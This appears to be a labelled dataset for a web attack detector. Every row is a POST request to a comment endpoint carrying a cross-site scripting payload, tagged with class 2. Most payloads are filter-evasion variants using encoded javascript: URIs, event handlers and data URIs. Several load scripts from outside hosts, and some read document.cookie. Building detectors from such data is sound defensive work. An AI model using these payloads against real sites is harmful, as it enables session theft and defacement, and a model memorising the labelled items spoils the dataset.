+"POST /comment?text=<A HREF=""http://0102.0146.0007.00000223/"">XSS</A>",2
+"POST /comment?text=<A HREF=""htt	p://6	6.000146.0x7.147/"">XSS</A>",2
+"POST /comment?text=<iframe %00 src=""&Tab;javascript:prompt(8103)&Tab;""%00>",2
+POST /comment?text=<svg><style>{font-family&colon;'<iframe/onload=confirm(1)>',2
+"POST /comment?text=<input/onmouseover=""javaSCRIPT&colon;confirm&lpar;1&rpar;""",2
+POST /comment?text=<sVg><scRipt %00>alert&lpar;1&rpar; {Opera},2
+POST /comment?text=<img/src=`%00` onerror=this.onerror=confirm(1),2
+"POST /comment?text=<form><isindex formaction=""javascript&colon;confirm(1)""",2
+POST /comment?text=<img src=`%00`&NewLine; onerror=alert(7928)&NewLine;,2
+POST /comment?text=<script/&Tab; src='https://dl.dropbox.com/u/13018058/js.js' /&Tab;></script>,2
+POST /comment?text=<ScRipT 5-0*3+9/3=>prompt(2296)</ScRipT giveanswerhere=?,2
+"POST /comment?text=<iframe/src=""data:text/html;&Tab;base64&Tab;,PGJvZHkgb25sb2FkPWFsZXJ0KDEpPg=="">",2
+POST /comment?text=<script /*%00*/>/*%00*/alert(8053)/*%00*/</script /*%00*/,2
+POST /comment?text=&#34;&#62;<h1/onmouseover='\u0061lert(1)'>%00,2
+"POST /comment?text=<iframe/src=""data:text/html,<svg &#111;&#110;load=alert(5412)>"">",2
+"POST /comment?text=<meta content=""&NewLine; 1 &NewLine;; JAVASCRIPT&colon; alert(2609)"" http-equiv=""refresh""/>",2
+"POST /comment?text=<svg><script xlink:href=data&colon;,window.open('https://www.google.com/')></script",2
+POST /comment?text=<svg><script x:href='https://dl.dropbox.com/u/13018058/js.js' {Opera},2
+"POST /comment?text=<meta http-equiv=""refresh"" content=""0;url=javascript:confirm(1)"">",2
+POST /comment?text=<iframe src=javascript&colon;alert&lpar;document&period;location&rpar;>,2
+"POST /comment?text=<form><a href=""javascript:\u0061lert&#x28;1&#x29;"">X",2
+"POST /comment?text=</script><img/*%00/src=""worksinchrome&colon;prompt&#x28;1440&#x29;""/%00*/onerror='eval(src)'>",2
+POST /comment?text=<img/&#09;&#10;&#11; src=`~` onerror=prompt(4464)>,2
+"POST /comment?text=<form><iframe &#09;&#10;&#11; src=""javascript&#58;alert(8045)""&#11;&#10;&#09;;>",2
+"POST /comment?text=<a href=""data:application/x-x509-user-cert;&NewLine;base64&NewLine;,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==""&#09;&#10;&#11;>X</a",2
+POST /comment?text=http://www.google<script .com>alert(document.location)</script,2
+"POST /comment?text=<a&#32;href&#61;&#91;&#00;&#93;""&#00; onmouseover=prompt&#40;9421&#41;&#47;&#47;"">XYZ</a",2
+POST /comment?text=<img/src=@&#32;&#13; onerror = prompt('&#49&#49&#49&#49;'),2
+POST /comment?text=<style/onload=prompt&#40;'&#88;&#83;&#83;'&#41;,2
+POST /comment?text=<script ^__^>alert(String.fromCharCode(49))</script ^__^,2
+POST /comment?text=</style &#32;><script &#32; :-(>/**/alert(document.location)/**/</script &#32; :-(,2
+"POST /comment?text=&#00;</form><input type&#61;""date"" onfocus=""alert(6317)"">",2
+POST /comment?text=<form><textarea &#13; onkeyup='\u0061\u006C\u0065\u0072\u0074&#x28;1&#x29;'>,2
+POST /comment?text=<script /***/>/***/confirm('\uFF41\uFF4C\uFF45\uFF52\uFF54\u1455\uFF11\u1450')/***/</script /***/,2
+POST /comment?text=<iframe srcdoc='&lt;body onload=prompt&lpar;1411&rpar;&gt;'>,2
+"POST /comment?text=<a href=""javascript:void(0)"" onmouseover=&NewLine;javascript:alert(0449)&NewLine;>X</a>",2
+POST /comment?text=<script ~~~>alert(0%0)</script ~~~>,2
+POST /comment?text=<style/onload=&lt;!--&#09;&gt;&#10;alert&#10;&lpar;1&rpar;>,2
+POST /comment?text=<///style///><span %2F onmousemove='alert&lpar;1&rpar;'>SPAN,2
+POST /comment?text=<img/src='http://i.imgur.com/P8mL8.jpg' onmouseover=&Tab;prompt(0701),2
+POST /comment?text=&#34;&#62;<svg><style>{-o-link-source&colon;'<body/onload=confirm(1)>',2
+POST /comment?text=&#13;<blink/&#13; onmouseover=pr&#x6F;mp&#116;(1)>OnMouseOver {Firefox & Opera},2
+POST /comment?text=<marquee onstart='javascript:alert&#x28;1&#x29;'>^__^,2
+"POST /comment?text=<div/style=""width:expression(confirm(1))"">X</div> {IE7}",2
+POST /comment?text=<iframe/%00/ src=javaSCRIPT&colon;alert(1411),2
+POST /comment?text=//<form/action=javascript&#x3A;alert&lpar;document&period;cookie&rpar;><input/type='submit'>//,2
+"POST /comment?text=/*iframe/src*/<iframe/src=""<iframe/src=@""/onload=prompt(9899) /*iframe/src*/>",2
+POST /comment?text=//|\\ <script //|\\ src='https://dl.dropbox.com/u/13018058/js.js'> //|\\ </script //|\\,2
+POST /comment?text=</font>/<svg><style>{src&#x3A;'<style/onload=this.onload=confirm(1)>'</font>/</style>,2
+"POST /comment?text=<a/href=""javascript:&#13; javascript:prompt(2484)""><input type=""X"">",2
+POST /comment?text=</plaintext\></|\><plaintext/onmouseover=prompt(4714),2
+POST /comment?text=</svg>''<svg><script 'AQuickBrownFoxJumpsOverTheLazyDog'>alert&#x28;1&#x29; {Opera},2
+"POST /comment?text=<a href=""javascript&colon;\u0061&#x6C;&#101%72t&lpar;1&rpar;""><button>",2
+POST /comment?text=<div onmouseover='alert&lpar;1&rpar;'>DIV</div>,2
+"POST /comment?text=<iframe style=""position:absolute;top:0;left:0;width:100%;height:100%"" onmouseover=""prompt(0738)"">",2
+"POST /comment?text=<a href=""jAvAsCrIpT&colon;alert&lpar;1&rpar;"">X</a>",2
+"POST /comment?text=<embed src=""http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf"">",2
+"POST /comment?text=<object data=""http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf"">",2
+"POST /comment?text=<var onmouseover=""prompt(0565)"">On Mouse Over</var>",2
+POST /comment?text=<a href=javascript&colon;alert&lpar;document&period;cookie&rpar;>Click Here</a>,2
+"POST /comment?text=<img src=""/"" =_="" title=""onerror='prompt(6492)'"">",2
+POST /comment?text=<%<!--'%><script>alert(1804);</script -->,2
+"POST /comment?text=<script src=""data:text/javascript,alert(9252)""></script>",2
+POST /comment?text=<iframe/src \/\/onload = prompt(5682),2
+POST /comment?text=<iframe/onreadystatechange=alert(9115),2
+POST /comment?text=<svg/onload=alert(5553),2
+POST /comment?text=<input value=<><iframe/src=javascript:confirm(1),2
+"POST /comment?text=<input type=""text"" value=`` <div/onmouseover='alert(2702)'>X</div>",2
+POST /comment?text=http://www.<script>alert(1844)</script .com,2
+POST /comment?text=<iframe src=j&NewLine;&Tab;a&NewLine;&Tab;&Tab;v&NewLine;&Tab;&Tab;&Tab;a&NewLine;&Tab;&Tab;&Tab;&Tab;s&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;c&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;r&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;i&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;p&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;t&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&colon;a&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;l&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;e&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;r&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;t&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;28&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;1&NewLine;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;&Tab;%29></iframe>,2
+POST /comment?text=<svg><script ?>alert(8510),2
+POST /comment?text=<iframe src=j&Tab;a&Tab;v&Tab;a&Tab;s&Tab;c&Tab;r&Tab;i&Tab;p&Tab;t&Tab;:a&Tab;l&Tab;e&Tab;r&Tab;t&Tab;%28&Tab;1&Tab;%29></iframe>,2
+POST /comment?text=<img src=`xx:xx`onerror=alert(4153)>,2
+"POST /comment?text=<object type=""text/x-scriptlet"" data=""http://jsfiddle.net/XLE63/ ""></object>",2
+"POST /comment?text=<meta http-equiv=""refresh"" content=""0;javascript&colon;alert(3787)""/>",2
+"POST /comment?text=<math><a xlink:href=""//jsfiddle.net/t846h/"">click",2
+"POST /comment?text=<embed code=""http://businessinfo.co.uk/labs/xss/xss.swf"" allowscriptaccess=always>",2
+POST /comment?text=<svg contentScriptType=text/vbs><script>MsgBox+1,2
+"POST /comment?text=<a href=""data:text/html;base64_,<svg/onload=\u0061&#x6C;&#101%72t(1)>"">X</a",2
+POST /comment?text=<iframe/onreadystatechange=\u0061\u006C\u0065\u0072\u0074('\u0061') worksinIE>,2
+POST /comment?text=<script>~'\u0061' ; \u0074\u0068\u0072\u006F\u0077 ~ \u0074\u0068\u0069\u0073. \u0061\u006C\u0065\u0072\u0074(~'\u0061')</script U+,2
+"POST /comment?text=<script/src=""data&colon;text%2Fj\u0061v\u0061script,\u0061lert('\u0061')""></script a=\u0061 & /=%2F",2
+"POST /comment?text=<script/src=data&colon;text/j\u0061v\u0061&#115&#99&#114&#105&#112&#116,\u0061%6C%65%72%74(/XSS/)></script",2
+POST /comment?text=<object data=javascript&colon;\u0061&#x6C;&#101%72t(1)>,2
+POST /comment?text=<script>+-+-1-+-+alert(4141)</script>,2
+POST /comment?text=<body/onload=&lt;!--&gt;&#10alert(4397)>,2
+POST /comment?text=<script itworksinallbrowsers>/*<script* */alert(3068)</script,2
+POST /comment?text=<img src ?itworksonchrome?\/onerror = alert(0008),2
+POST /comment?text=<svg><script>//&NewLine;confirm(1);</script </svg>,2
+POST /comment?text=<svg><script onlypossibleinopera:-)> alert(6365),2
+POST /comment?text=<a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa aaaaaaaaa aaaaaaaaaa href=j&#97v&#97script&#x3A;&#97lert(1)>ClickMe,2
+POST /comment?text=<script x> alert(8948) </script 1=2,2
+"POST /comment?text=<div/onmouseover='alert(8630)'> style=""x:"">",2
+POST /comment?text=<--`<img/src=` onerror=alert(0276)> --!>,2
+"POST /comment?text=<script/src=&#100&#97&#116&#97:text/&#x6a&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x000070&#x074,&#x0061;&#x06c;&#x0065;&#x00000072;&#x00074;(1)></script>",2
+"POST /comment?text=<div style=""position:absolute;top:0;left:0;width:100%;height:100%"" onmouseover=""prompt(9046)"" onclick=""alert(9046)"">x</button>",2
+"POST /comment?text=""><img src=x onerror=window.open('https://www.google.com/');>",2
+POST /comment?text=<form><button formaction=javascript&colon;alert(1282)>CLICKME,2
+"POST /comment?text=<math><a xlink:href=""//jsfiddle.net/t846h/"">click",2
+"POST /comment?text=<object data=data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+></object>",2
+"POST /comment?text=<iframe src=""data:text/html,%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%31%29%3C%2F%73%63%72%69%70%74%3E""></iframe>",2
+"POST /comment?text=<a href=""data:text/html;blabla,&#60&#115&#99&#114&#105&#112&#116&#32&#115&#114&#99&#61&#34&#104&#116&#116&#112&#58&#47&#47&#115&#116&#101&#114&#110&#101&#102&#97&#109&#105&#108&#121&#46&#110&#101&#116&#47&#102&#111&#111&#46&#106&#115&#34&#62&#60&#47&#115&#99&#114&#105&#112&#116&#62&#8203"">Click Me</a>",2
